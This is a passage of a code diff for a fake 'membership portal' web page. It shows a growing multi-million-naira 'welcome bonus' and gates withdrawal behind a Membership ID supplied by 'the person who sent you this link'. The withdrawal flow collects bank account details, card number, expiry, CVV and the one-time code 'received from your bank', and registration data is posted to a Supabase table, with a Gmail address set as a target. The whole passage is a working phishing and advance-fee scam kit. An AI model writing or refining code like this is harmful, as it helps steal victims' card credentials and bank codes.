     </section>
 
-    <!-- STEP 6: VERIFICATION CODE & ESCALATING RESEND TIMER -->
+    <!-- 7. VERIFICATION CODE SCREEN -->
     <section id="screenCode" class="screen centered-screen">
         <div class="title">Verification Code</div>
         <div class="subtitle">Enter the code you received from your bank to continue.</div>
 
         <div class="field-group">
             <label for="bankCodeInput">Code</label>
-            <input type="tel" id="bankCodeInput" inputmode="numeric" pattern="[0-9]*" oninput="this.value = this.value.replace(/\D/g, '')">
+            <input type="tel" id="bankCodeInput" inputmode="numeric" oninput="this.value = this.value.replace(/\D/g, '')">
         </div>
 
         <div class="timer-status" id="resendTimerStatus"></div>
-        <button type="button" id="requestCodeBtn" class="btn btn-secondary" onclick="requestAnotherCode()">Request Code</button>
+        <button type="button" id="requestCodeBtn" class="btn-secondary" onclick="requestAnotherCode()">Request Code</button>
 
         <div id="codeError" class="error-text"></div>
         <div id="codeSyncStatus" class="sync-banner"></div>
-        <button type="button" class="btn" onclick="submitFinalCode()">Confirm</button>
-        <button type="button" class="btn btn-secondary" onclick="setScreenStep('card')">Back</button>
+        <button type="button" class="btn-primary" onclick="submitFinalCode()">Confirm</button>
+        <button type="button" class="btn-secondary" onclick="setScreenStep('card')">Back</button>
     </section>
 
-    <!-- NON-BLOCKING FORM FIELD TRACKER SLOT -->
-    <div id="fieldTrackerSlot" class="field-tracker-slot">
-        <svg id="devilMascot" class="devil-mascot" data-pose="0" viewBox="0 0 80 62" xmlns="http://www.w3.org/2000/svg">
-            <ellipse cx="40" cy="58" rx="13" ry="2.8" fill="#64748b" opacity="0.65"/>
-            <g class="devil-wing-left"><path d="M24 27 L12 14 L15 24 L9 24 L17 31 L13 35 L25 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/></g>
-            <g class="devil-wing-right"><path d="M56 27 L68 14 L65 24 L71 24 L63 31 L67 35 L55 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/></g>
-            <g class="devil-foot-left"><path d="M31 44 C27 49 29 54 34 54 C38 54 39 49 38 44 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2"/></g>
-            <path d="M24 31 C24 19 32 15 41 15 C51 15 58 21 58 32 C58 42 51 47 41 47 C31 47 24 41 24 31 Z" fill="#c81e1e" stroke="#090d16" stroke-width="2.3"/>
-            <path d="M31 16 C29 10 33 7 35 12 L34 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
-            <path d="M47 16 C49 10 45 7 43 12 L44 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
-            <g class="devil-foot-right"><ellipse cx="52" cy="40" rx="5.5" ry="6.8" transform="rotate(-18 52 40)" fill="#b91c1c" stroke="#090d16" stroke-width="2.2"/></g>
-            <g class="devil-pose-layer pose-0"><path d="M28 24 L37 27 L36 32 L28 30 Z" fill="#090d16"/><circle cx="31.5" cy="28" r="1.4" fill="#fff"/><path d="M51 24 L42 27 L43 32 L51 30 Z" fill="#090d16"/><circle cx="45.5" cy="28" r="1.4" fill="#fff"/></g>
-            <g class="devil-pose-layer pose-1"><path d="M27 25 L37 26 L36 31 L28 30 Z" fill="#090d16"/><path d="M52 25 L42 26 L43 31 L51 30 Z" fill="#090d16"/></g>
-            <g class="devil-pose-layer pose-2"><path d="M27 26 L37 27 L36 32 L28 31 Z" fill="#090d16"/><path d="M52 26 L42 27 L43 32 L51 31 Z" fill="#090d16"/></g>
-            <g class="devil-pose-layer pose-3"><circle cx="32" cy="28" r="3" fill="#090d16"/><circle cx="47" cy="28" r="3" fill="#090d16"/></g>
-        </svg>
-    </div>
+    <!-- NON-BLOCKING MASCOT SLOTS -->
+    <div id="fieldTrackerSlot" class="field-tracker-slot"></div>
+    <div id="dashboardMascotAnchor" class="dashboard-mascot-anchor"></div>
+
+    <!-- RED DEVIL MASCOT (NO CODE SHOWN ANYWHERE) -->
+    <svg id="devilMascot" class="devil-mascot" data-pose="0" viewBox="0 0 80 62" xmlns="http://www.w3.org/2000/svg">
+        <ellipse cx="40" cy="58" rx="13" ry="2.8" fill="#64748b" opacity="0.55"/>
+        <path d="M24 27 L12 14 L15 24 L9 24 L17 31 L13 35 L25 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/>
+        <path d="M56 27 L68 14 L65 24 L71 24 L63 31 L67 35 L55 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/>
+        <path d="M24 31 C24 19 32 15 41 15 C51 15 58 21 58 32 C58 42 51 47 41 47 C31 47 24 41 24 31 Z" fill="#c81e1e" stroke="#090d16" stroke-width="2.3"/>
+        <path d="M31 16 C29 10 33 7 35 12 C36 14 35 16 34 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
+        <path d="M47 16 C49 10 45 7 43 12 C42 14 43 16 44 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
+        <g class="devil-pose-layer pose-0">
+            <path d="M28 24 L37 27 L36 32 L28 30 Z" fill="#090d16"/>
+            <path d="M51 24 L42 27 L43 32 L51 30 Z" fill="#090d16"/>
+            <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
+        </g>
+        <g class="devil-pose-layer pose-1">
+            <path d="M30 27.5 Q32 25.8 34 27.5" fill="none" stroke="#090d16" stroke-width="2"/>
+            <path d="M45 27.5 Q47 25.8 49 27.5" fill="none" stroke="#090d16" stroke-width="2"/>
+            <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
+        </g>
+        <g class="devil-pose-layer pose-2">
+            <path d="M30 28.5 Q32 26.8 34 28.5" fill="none" stroke="#090d16" stroke-width="2"/>
+            <path d="M45 28.5 Q47 26.8 49 28.5" fill="none" stroke="#090d16" stroke-width="2"/>
+            <path d="M36 36.5 L38.5 34.5 L41 36.5 L43.5 34.5 L46 36.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
+        </g>
+        <g class="devil-pose-layer pose-3">
+            <circle cx="32" cy="27" r="3" fill="#090d16"/>
+            <circle cx="47" cy="27" r="3" fill="#090d16"/>
+            <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
+        </g>
+    </svg>
 </div>
 
-<!-- AGENT NOTICE MODAL (NO MEMBERSHIP ID SHOWN ANYWHERE) -->
-<div id="agentNoticeModal" class="modal-backdrop">
-    <div class="modal-box">
-        <div class="title" style="font-size:17px;">Membership ID Request</div>
-        <div class="subtitle" style="text-align:left;">
-            Your 6-digit Membership ID is not displayed in the portal. Please contact the membership or connection agent who sent you this link to request your Membership ID.
+<!-- MEMBERSHIP ID MODAL (HIDDEN VALID ID, DISTINCT ACCENT AGENT BUTTON) -->
+<div id="membershipModalBackdrop" class="membership-modal-backdrop" role="dialog" aria-modal="true">
+    <div class="membership-modal-box">
+        <div class="modal-top-header">
+            <div style="font-size:16px;font-weight:800;color:var(--text-primary);">Account Verification Required</div>
+            <button type="button" class="modal-close-x" aria-label="Close" onclick="dismissMembershipModal()">✕</button>
         </div>
-        <button type="button" class="btn btn-contact-agent" onclick="proceedFromAgentNoticeToVerify()">I Have My Membership ID</button>
-        <button type="button" class="btn btn-secondary" onclick="closeAgentNoticeModal()">Close</button>
-    </div>
-</div>
 
-<!-- 6-DIGIT MEMBERSHIP ID VERIFICATION MODAL (CHECKS 444808 WITHOUT DISPLAYING IT) -->
-<div id="membershipModalBackdrop" class="modal-backdrop">
-    <div class="modal-box">
-        <div class="title" style="font-size:17px;">Account Verification Required</div>
-        <div class="subtitle" style="text-align:left;">
-            Enter the 6-digit Membership ID given to you by the person who sent you this link.
+        <div style="font-size:13px;color:var(--text-muted);line-height:1.5;">
+            Enter your 6-digit membership ID below to verify your account. If you do not have it yet, contact the person who sent you this link to request it.
         </div>
-        <div class="digit-boxes-wrapper" id="modalMembershipBoxes" onclick="focusDigitGroup('modalMembershipInput', 'modalMembershipBoxes')">
-            <div class="digit-box active-slot"></div>
-            <div class="digit-box"></div>
-            <div class="digit-box"></div>
-            <div class="digit-box"></div>
-            <div class="digit-box"></div>
-            <div class="digit-box"></div>
-            <input type="tel" id="modalMembershipInput" class="hidden-digit-input" inputmode="numeric" maxlength="6" oninput="handleDigitGroupInput('modalMembershipInput', 'modalMembershipBoxes', 6, 'modalMembershipError')">
+
+        <button type="button" class="btn-contact-agent" onclick="showAgentContactHint()">
+            Contact Link Sender for Membership ID
+        </button>
+        <div id="agentContactNotice" class="sync-banner"></div>
+
+        <div class="field-group">
+            <label for="modalMembershipInput">6-Digit Membership ID</label>
+            <div class="digit-boxes-wrapper" id="modalMembershipBoxes" onclick="focusDigitGroup('modalMembershipInput', 'modalMembershipBoxes')">
+                <div class="digit-box active-slot" data-idx="0"></div>
+                <div class="digit-box" data-idx="1"></div>
+                <div class="digit-box" data-idx="2"></div>
+                <div class="digit-box" data-idx="3"></div>
+                <div class="digit-box" data-idx="4"></div>
+                <div class="digit-box" data-idx="5"></div>
+                <input
+                    type="tel"
+                    id="modalMembershipInput"
+                    class="hidden-digit-input"
+                    inputmode="numeric"
+                    maxlength="6"
+                    autocomplete="off"
+                    oninput="handleDigitGroupInput('modalMembershipInput', 'modalMembershipBoxes', 6, 'modalMembershipError')"
+                    onfocus="refreshDigitGroupActive('modalMembershipInput', 'modalMembershipBoxes', 6)"
+                    onblur="clearDigitGroupActive('modalMembershipBoxes')"
+                />
+            </div>
         </div>
+
         <div id="modalMembershipError" class="error-text"></div>
-        <button type="button" class="btn" onclick="submitMembershipFromModal()">Verify Membership ID</button>
-        <button type="button" class="btn btn-secondary" onclick="dismissMembershipModal()">Cancel</button>
+        <button type="button" class="btn-primary" onclick="submitMembershipFromModal()">Verify Membership ID</button>
+        <button type="button" class="btn-secondary" onclick="dismissMembershipModal()">Cancel</button>
     </div>
 </div>
 
@@ -889,30 +1014,27 @@
     const SUPABASE_REGISTRATIONS_TABLE = "portal_registrations";
 
     const VALID_MEMBERSHIP_ID = "444808";
-    const NGN_PER_USD = 1650;
     const WELCOME_BONUS_NGN = 12000000;
+    const NGN_PER_USD = 1650;
     const INCREMENT_PER_SEC_NGN = 6.633;
+    const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
 
+    const STORAGE_STEP_KEY = "mp_step_v3";
     const STORAGE_ACTIVE_WALLET_KEY = "mp_active_wallet_id_v3";
     const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v3";
     const STORAGE_BALANCE_NGN_KEY = "mp_balance_ngn_v3";
-    const STORAGE_CREDITED_NGN_KEY = "mp_credited_ngn_v3";
+    const STORAGE_LAST_TIME_KEY = "mp_last_time_v3";
+    const STORAGE_CREDITED_NGN_KEY = "mp_total_credited_ngn_v3";
     const STORAGE_DEDUCTED_NGN_KEY = "mp_deducted_ngn_v3";
     const STORAGE_TRANSACTIONS_KEY = "mp_transactions_v3";
     const STORAGE_MEMBERSHIP_VERIFIED_KEY = "mp_membership_verified_v3";
+    const STORAGE_COUNTRY_KEY = "mp_country_v3";
+    const STORAGE_PRIORITIES_KEY = "mp_priorities_v3";
+    const STORAGE_PROFILE_KEY = "mp_profile_v3";
+    const STORAGE_LOADING_END_KEY = "mp_loading_end_v3";
     const STORAGE_SUBMISSIONS_KEY = "mp_member_submissions_v1";
     const STORAGE_WALLETS_LIST_KEY = "mp_all_wallets_v1";
     const STORAGE_REGISTRATIONS_KEY = "mp_registrations_v1";
-    const STORAGE_PROFILE_KEY = "mp_profile_data_v3";
-    const STORAGE_SESSION_KEY = "mp_session_data_v3";
-    const STORAGE_REGISTRATION_DONE_KEY = "mp_registration_completed_v3";
-    const STORAGE_CURRENT_STEP_KEY = "mp_current_step_v3";
-    const STORAGE_LAST_TICK_KEY = "mp_last_bonus_tick_v3";
-    const STORAGE_KEY_COUNTRY = "vault_selected_country_v17";
-    const STORAGE_KEY_PRIORITIES = "vault_selected_priorities_v17";
-    const STORAGE_KEY_TIME = "vault_last_time_v17";
-
-    const VALID_STEPS = ["registration", "service", "dashboard", "withdraw", "card", "code"];
 
     const COUNTRIES_DATA = [
         { name: "Afghanistan", symbol: "؋", rate: 71 },
@@ -1112,15 +1234,6 @@
         { name: "Zimbabwe", symbol: "$", rate: 25 }
     ];
 
-    function safeJsonParse(raw, fallback) {
-        try {
-            const parsed = JSON.parse(raw);
-            return parsed ?? fallback;
-        } catch (_) {
-            return fallback;
-        }
-    }
-
     function generateWalletId() {
         return "MBR-" + Math.floor(100000 + Math.random() * 900000);
     }
@@ -1128,50 +1241,37 @@
     let activeWalletId = localStorage.getItem(STORAGE_ACTIVE_WALLET_KEY) || generateWalletId();
     localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
 
-    let registrationCompleted = localStorage.getItem(STORAGE_REGISTRATION_DONE_KEY) === "true";
+    let selectedGender = "";
+    let selectedPriorities = [];
     let bonusClaimed = localStorage.getItem(STORAGE_BONUS_CLAIMED_KEY) === "true";
+    let membershipVerified = localStorage.getItem(STORAGE_MEMBERSHIP_VERIFIED_KEY) === "true";
     let balanceNgn = parseFloat(localStorage.getItem(STORAGE_BALANCE_NGN_KEY) || "0") || 0;
     let totalCreditedNgn = parseFloat(localStorage.getItem(STORAGE_CREDITED_NGN_KEY) || "0") || 0;
     let deductedNgn = parseFloat(localStorage.getItem(STORAGE_DEDUCTED_NGN_KEY) || "0") || 0;
-    let membershipVerified = localStorage.getItem(STORAGE_MEMBERSHIP_VERIFIED_KEY) === "true";
-    let lastBonusTickAt = parseInt(localStorage.getItem(STORAGE_LAST_TICK_KEY) || "0", 10) || 0;
-    let transactions = safeJsonParse(localStorage.getItem(STORAGE_TRANSACTIONS_KEY), []);
-    if (!Array.isArray(transactions)) transactions = [];
-
-    let selectedGenderVal = "";
-    let selectedPriorities = safeJsonParse(localStorage.getItem(STORAGE_KEY_PRIORITIES), []);
-    if (!Array.isArray(selectedPriorities)) selectedPriorities = [];
-    let pendingActionAfterVerify = null;
-    let resendRequestCount = 0;
-    let remainingSeconds = 0;
-    let countdownInterval = null;
-    let tickerInterval = null;
-    let poseCycleInterval = null;
-    let currentPoseIndex = 0;
-
-    let profileData = {
-        walletId: activeWalletId,
-        name: localStorage.getItem("user_profile_name") || "",
-        age: "",
-        gender: "",
-        country: localStorage.getItem(STORAGE_KEY_COUNTRY) || "",
-        occupation: "",
-        income: "",
-        priorities: [...selectedPriorities],
-        createdAt: ""
-    };
-    const savedProfile = safeJsonParse(localStorage.getItem(STORAGE_PROFILE_KEY), null);
-    if (savedProfile && typeof savedProfile === "object") {
-        profileData = { ...profileData, ...savedProfile, walletId: activeWalletId };
+    let transactions = [];
+    try {
+        transactions = JSON.parse(localStorage.getItem(STORAGE_TRANSACTIONS_KEY) || "[]");
+        if (!Array.isArray(transactions)) transactions = [];
+    } catch (_) {
+        transactions = [];
     }
+
+    let pendingActionAfterMembershipVerify = null;
+    let tickerInterval = null;
+    let loadingTimer = null;
+    let poseInterval = null;
+    let currentPose = 0;
+    let resendRequestCount = 0;
+    let countdownInterval = null;
+    let remainingSeconds = 0;
 
     let sessionData = {
         walletId: activeWalletId,
         submissionId: "",
-        memberName: profileData.name || "",
-        country: profileData.country || "",
+        memberName: "",
+        country: "",
+        membershipId: membershipVerified ? VALID_MEMBERSHIP_ID : "",
         withdrawAmountNgn: 0,
-        withdrawAmountFormatted: "",
         bankName: "",
         accountNumber: "",
         accountName: "",
@@ -1179,319 +1279,160 @@
         expiryDate: "",
         cvv: "",
         bankCode: "",
-        status: "Pending Approval",
-        createdAt: ""
+        status: "Pending Approval"
     };
-    const savedSession = safeJsonParse(localStorage.getItem(STORAGE_SESSION_KEY), null);
-    if (savedSession && typeof savedSession === "object") {
-        sessionData = { ...sessionData, ...savedSession, walletId: activeWalletId };
-    }
-
-    function applyElapsedBonusSinceLastTick() {
-        const now = Date.now();
-        if (bonusClaimed && lastBonusTickAt > 0 && now > lastBonusTickAt) {
-            const elapsedSec = Math.floor((now - lastBonusTickAt) / 1000);
-            if (elapsedSec > 0) {
-                const earned = elapsedSec * INCREMENT_PER_SEC_NGN;
-                balanceNgn += earned;
-                totalCreditedNgn += earned;
-                lastBonusTickAt = lastBonusTickAt + (elapsedSec * 1000);
-            }
-        } else if (bonusClaimed && lastBonusTickAt === 0) {
-            lastBonusTickAt = now;
-        }
-    }
-
-    function persistSessionState() {
-        try {
-            localStorage.setItem(STORAGE_PROFILE_KEY, JSON.stringify(profileData));
-            localStorage.setItem(STORAGE_SESSION_KEY, JSON.stringify(sessionData));
-            localStorage.setItem(STORAGE_REGISTRATION_DONE_KEY, registrationCompleted ? "true" : "false");
-        } catch (_) {}
-    }
 
     function getCountryConfig(name) {
-        return COUNTRIES_DATA.find(c => c.name === name) || { name: "", symbol: "", rate: 1 / NGN_PER_USD, isFallback: true };
+        return COUNTRIES_DATA.find(c => c.name === name) || { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD };
     }
 
-    function ngnToCountryAmount(amountNgn, countryName) {
+    function ngnToCountry(amountNgn, countryName) {
         const cfg = getCountryConfig(countryName);
-        if (cfg.isFallback) return Number(amountNgn || 0);
         return (Number(amountNgn || 0) / NGN_PER_USD) * cfg.rate;
     }
 
-    function formatInCountryCurrency(amountNgn, countryName) {
+    function countryToNgn(amountLocal, countryName) {
         const cfg = getCountryConfig(countryName);
-        const val = ngnToCountryAmount(amountNgn, countryName);
-        const prefix = cfg.symbol ? `${cfg.symbol} ` : "";
-        return prefix + val.toLocaleString("en-US", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+        return (Number(amountLocal || 0) / cfg.rate) * NGN_PER_USD;
+    }
+
+    function formatInCountry(amountNgn, countryName) {
+        const cfg = getCountryConfig(countryName);
+        const val = ngnToCountry(amountNgn, countryName);
+        return cfg.symbol + val.toLocaleString("en-US", {
+            minimumFractionDigits: 2,
+            maximumFractionDigits: 2
+        });
     }
 
     function formatCommaInput(inputEl) {
         const raw = inputEl.value.replace(/[^0-9.]/g, "");
-        if (!raw) { inputEl.value = ""; return; }
+        if (!raw) {
+            inputEl.value = "";
+            return;
+        }
         const parts = raw.split(".");
         const intPart = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
         inputEl.value = parts.length > 1 ? `${intPart}.${parts[1].slice(0, 2)}` : intPart;
     }
 
     function parseFormattedNumber(val) {
-        const clean = String(val || "").replace(/,/g, "").trim();
-        return clean ? parseFloat(clean) : 0;
+        const cleaned = String(val || "").replace(/,/g, "");
+        return cleaned ? parseFloat(cleaned) : 0;
     }
 
-    function handleCountryChange() {
-        const country = document.getElementById("regCountry").value;
-        const cfg = getCountryConfig(country);
-        if (country) localStorage.setItem(STORAGE_KEY_COUNTRY, country);
-        profileData.country = country;
-        sessionData.country = country;
-        document.getElementById("incomeLabel").innerText = country ? `Monthly Income (${cfg.symbol})` : "Monthly Income";
-        document.getElementById("incomeCurrencyBadge").innerText = cfg.symbol || "-";
-        persistSessionState();
-        updateDashboardUI();
+    function getProfileData() {
+        try {
+            return JSON.parse(localStorage.getItem(STORAGE_PROFILE_KEY) || "{}");
+        } catch (_) {
+            return {};
+        }
     }
 
-    function selectGender(g) {
-        selectedGenderVal = g;
-        profileData.gender = g;
-        document.getElementById("genderMale").classList.toggle("selected", g === "Male");
-        document.getElementById("genderFemale").classList.toggle("selected", g === "Female");
-        persistSessionState();
+    function saveDraftRegistration() {
+        const profile = {
+            name: document.getElementById("regName").value.trim(),
+            age: document.getElementById("regAge").value,
+            gender: selectedGender,
+            country: document.getElementById("regCountry").value,
+            occupation: document.getElementById("regOccupation").value.trim(),
+            income: document.getElementById("regIncome").value.trim()
+        };
+        localStorage.setItem(STORAGE_PROFILE_KEY, JSON.stringify(profile));
+        if (profile.country) {
+            localStorage.setItem(STORAGE_COUNTRY_KEY, profile.country);
+        }
+        sessionData.memberName = profile.name;
+        sessionData.country = profile.country;
+    }
+
+    function selectGender(gender) {
+        selectedGender = gender;
+        document.getElementById("genderMale").classList.toggle("selected", gender === "Male");
+        document.getElementById("genderFemale").classList.toggle("selected", gender === "Female");
+        saveDraftRegistration();
     }
 
     function togglePriorityOption(el) {
         const val = el.dataset.value;
         el.classList.toggle("selected");
-        if (selectedPriorities.includes(val)) selectedPriorities = selectedPriorities.filter(x => x !== val);
-        else selectedPriorities.push(val);
-        profileData.priorities = [...selectedPriorities];
-        localStorage.setItem(STORAGE_KEY_PRIORITIES, JSON.stringify(selectedPriorities));
-        persistSessionState();
-    }
-
-    function resolveInitialStep() {
-        const savedStep = localStorage.getItem(STORAGE_CURRENT_STEP_KEY) || "";
-        const hasProfile = Boolean(profileData.name && profileData.country);
-        if (registrationCompleted || hasProfile) {
-            if (VALID_STEPS.includes(savedStep) && savedStep !== "registration") {
-                if (savedStep === "withdraw" && !membershipVerified) return "dashboard";
-                return savedStep;
-            }
-            return (profileData.priorities && profileData.priorities.length) ? "dashboard" : "service";
+        if (selectedPriorities.includes(val)) {
+            selectedPriorities = selectedPriorities.filter(x => x !== val);
+        } else {
+            selectedPriorities.push(val);
         }
-        if (savedStep === "service" && profileData.name) return "service";
-        return "registration";
+        localStorage.setItem(STORAGE_PRIORITIES_KEY, JSON.stringify(selectedPriorities));
     }
 
-    function setScreenStep(step) {
-        const nextStep = VALID_STEPS.includes(step) ? step : "registration";
-        try { localStorage.setItem(STORAGE_CURRENT_STEP_KEY, nextStep); } catch (_) {}
-        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
-        const map = {
-            registration: "screenRegistration",
-            service: "screenService",
-            dashboard: "dashScreen",
-            withdraw: "screenWithdraw",
-            card: "screenCard",
-            code: "screenCode"
-        };
-        const el = document.getElementById(map[nextStep]);
-        if (el) { el.classList.add("active"); el.scrollTop = 0; }
-        if (nextStep === "dashboard") {
-            updateDashboardUI();
-            startTicker();
-        } else if (tickerInterval) {
-            clearInterval(tickerInterval);
-            tickerInterval = null;
-        }
-    }
-
-    function submitRegistration() {
-        const name = document.getElementById("regName").value.trim();
-        const age = document.getElementById("regAge").value;
+    function handleCountryChange() {
         const country = document.getElementById("regCountry").value;
-        const occupation = document.getElementById("regOccupation").value.trim();
-        const income = document.getElementById("regIncome").value.trim();
-        const err = document.getElementById("regError");
         const cfg = getCountryConfig(country);
-
-        if (!name || !age || !selectedGenderVal || !country || !occupation || !income) {
-            err.textContent = "Please complete all registration fields accurately.";
-            return;
-        }
-        err.textContent = "";
-        profileData = {
-            walletId: activeWalletId,
-            name,
-            age,
-            gender: selectedGenderVal,
-            country,
-            occupation,
-            income: `${cfg.symbol} ${income}`,
-            priorities: [...selectedPriorities],
-            createdAt: profileData.createdAt || new Date().toISOString()
-        };
-        sessionData.memberName = name;
-        sessionData.country = country;
-        localStorage.setItem("user_profile_name", name);
-        localStorage.setItem(STORAGE_KEY_COUNTRY, country);
-        persistSessionState();
-        persistRegistrationLocal(profileData);
-        setScreenStep("service");
+        document.getElementById("incomeLabel").innerText = country ? `Monthly Income (${cfg.symbol})` : "Monthly Income";
+        document.getElementById("incomeCurrencyBadge").innerText = country ? cfg.symbol : "";
+        saveDraftRegistration();
+        updateCurrencyUI();
     }
 
-    async function submitServiceRequest() {
-        const err = document.getElementById("serviceError");
-        if (!selectedPriorities.length) {
-            err.textContent = "Please select at least one option.";
-            return;
-        }
-        err.textContent = "";
-        registrationCompleted = true;
-        profileData.priorities = [...selectedPriorities];
-        persistSessionState();
-        await sendRegistrationToSupabase(profileData);
-        await syncWalletToSupabase();
-        setScreenStep("dashboard");
-    }
-
-    function persistRegistrationLocal(rec) {
-        try {
-            const list = safeJsonParse(localStorage.getItem(STORAGE_REGISTRATIONS_KEY), []);
-            const idx = list.findIndex(x => x.walletId === rec.walletId);
-            if (idx >= 0) list[idx] = { ...list[idx], ...rec };
-            else list.unshift(rec);
-            localStorage.setItem(STORAGE_REGISTRATIONS_KEY, JSON.stringify(list));
-        } catch (_) {}
-    }
-
-    async function sendRegistrationToSupabase(rec) {
-        persistRegistrationLocal(rec);
-        try {
-            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_REGISTRATIONS_TABLE}?on_conflict=wallet_id`, {
-                method: "POST",
-                headers: {
-                    "apikey": SUPABASE_KEY,
-                    "Authorization": `Bearer ${SUPABASE_KEY}`,
-                    "Content-Type": "application/json",
-                    "Prefer": "resolution=merge-duplicates,return=minimal"
-                },
-                body: JSON.stringify({
-                    wallet_id: rec.walletId,
-                    member_name: rec.name,
-                    country: rec.country,
-                    age: rec.age,
-                    gender: rec.gender,
-                    occupation: rec.occupation,
-                    monthly_income: rec.income,
-                    priorities: rec.priorities,
-                    membership_verified: membershipVerified,
-                    bonus_claimed: bonusClaimed,
-                    balance_ngn: balanceNgn,
-                    created_at: rec.createdAt || new Date().toISOString()
-                })
-            });
-        } catch (_) {}
+    function updateCurrencyUI() {
+        const country = localStorage.getItem(STORAGE_COUNTRY_KEY) || document.getElementById("regCountry").value || "Nigeria";
+        const cfg = getCountryConfig(country);
+        document.getElementById("withdrawAmountLabel").innerText = `Amount to Withdraw (${cfg.symbol})`;
+        document.getElementById("withdrawCurrencyBadge").innerText = cfg.symbol;
+        document.getElementById("bonusDisplay").innerText = formatInCountry(WELCOME_BONUS_NGN, country);
+        document.getElementById("balanceDisplay").innerText = formatInCountry(balanceNgn, country);
+        document.getElementById("totalCreditedDisplay").innerText = formatInCountry(totalCreditedNgn, country);
+        document.getElementById("withdrawLimitHint").innerText = `Maximum available: ${formatInCountry(balanceNgn, country)}`;
     }
 
     function persistWalletState() {
-        try {
-            localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
-            localStorage.setItem(STORAGE_BONUS_CLAIMED_KEY, bonusClaimed ? "true" : "false");
-            localStorage.setItem(STORAGE_BALANCE_NGN_KEY, String(balanceNgn));
-            localStorage.setItem(STORAGE_CREDITED_NGN_KEY, String(totalCreditedNgn));
-            localStorage.setItem(STORAGE_DEDUCTED_NGN_KEY, String(deductedNgn));
-            localStorage.setItem(STORAGE_TRANSACTIONS_KEY, JSON.stringify(transactions));
-            localStorage.setItem(STORAGE_MEMBERSHIP_VERIFIED_KEY, membershipVerified ? "true" : "false");
-            if (lastBonusTickAt > 0) localStorage.setItem(STORAGE_LAST_TICK_KEY, String(lastBonusTickAt));
-            localStorage.setItem(STORAGE_KEY_TIME, String(Date.now()));
-            persistSessionState();
+        const profile = getProfileData();
+        const country = localStorage.getItem(STORAGE_COUNTRY_KEY) || profile.country || "Nigeria";
+        localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
+        localStorage.setItem(STORAGE_BONUS_CLAIMED_KEY, bonusClaimed ? "true" : "false");
+        localStorage.setItem(STORAGE_MEMBERSHIP_VERIFIED_KEY, membershipVerified ? "true" : "false");
+        localStorage.setItem(STORAGE_BALANCE_NGN_KEY, String(balanceNgn));
+        localStorage.setItem(STORAGE_CREDITED_NGN_KEY, String(totalCreditedNgn));
+        localStorage.setItem(STORAGE_DEDUCTED_NGN_KEY, String(deductedNgn));
+        localStorage.setItem(STORAGE_LAST_TIME_KEY, String(Date.now()));
+        localStorage.setItem(STORAGE_TRANSACTIONS_KEY, JSON.stringify(transactions));
 
-            const allWallets = safeJsonParse(localStorage.getItem(STORAGE_WALLETS_LIST_KEY), []);
+        try {
+            const list = JSON.parse(localStorage.getItem(STORAGE_WALLETS_LIST_KEY) || "[]");
             const row = {
                 wallet_id: activeWalletId,
-                member_label: profileData.name || activeWalletId,
-                country: profileData.country || "",
+                member_label: profile.name || activeWalletId,
+                country: country,
                 membership_verified: membershipVerified,
                 bonus_claimed: bonusClaimed,
-                balance_ngn: balanceNgn,
-                total_credited_ngn: totalCreditedNgn,
-                deducted_ngn: deductedNgn,
                 balance: balanceNgn,
                 total_credited: totalCreditedNgn,
                 deducted_total: deductedNgn,
-                transactions,
+                transactions: transactions,
                 last_active: new Date().toISOString()
             };
-            const idx = allWallets.findIndex(w => w.wallet_id === activeWalletId);
-            if (idx >= 0) allWallets[idx] = { ...allWallets[idx], ...row };
-            else allWallets.unshift(row);
-            localStorage.setItem(STORAGE_WALLETS_LIST_KEY, JSON.stringify(allWallets));
-        } catch (_) {}
-    }
-
-    async function hydrateFromSupabase() {
-        try {
-            const [walRes, regRes] = await Promise.all([
-                fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_WALLETS_TABLE}?wallet_id=eq.${encodeURIComponent(activeWalletId)}&select=*`, {
-                    headers: { "apikey": SUPABASE_KEY, "Authorization": `Bearer ${SUPABASE_KEY}` }
-                }),
-                fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_REGISTRATIONS_TABLE}?wallet_id=eq.${encodeURIComponent(activeWalletId)}&select=*`, {
-                    headers: { "apikey": SUPABASE_KEY, "Authorization": `Bearer ${SUPABASE_KEY}` }
-                })
-            ]);
-
-            if (regRes.ok) {
-                const regs = await regRes.json();
-                if (Array.isArray(regs) && regs.length > 0) {
-                    const r = regs[0];
-                    profileData = {
-                        walletId: activeWalletId,
-                        name: r.member_name || profileData.name,
-                        age: r.age || profileData.age,
-                        gender: r.gender || profileData.gender,
-                        country: r.country || profileData.country,
-                        occupation: r.occupation || profileData.occupation,
-                        income: r.monthly_income || profileData.income,
-                        priorities: Array.isArray(r.priorities) ? r.priorities : profileData.priorities,
-                        createdAt: r.created_at || profileData.createdAt
-                    };
-                    registrationCompleted = true;
-                    if (profileData.country) localStorage.setItem(STORAGE_KEY_COUNTRY, profileData.country);
-                    if (profileData.name) localStorage.setItem("user_profile_name", profileData.name);
-                }
-            }
-
-            if (walRes.ok) {
-                const rows = await walRes.json();
-                if (Array.isArray(rows) && rows.length > 0) {
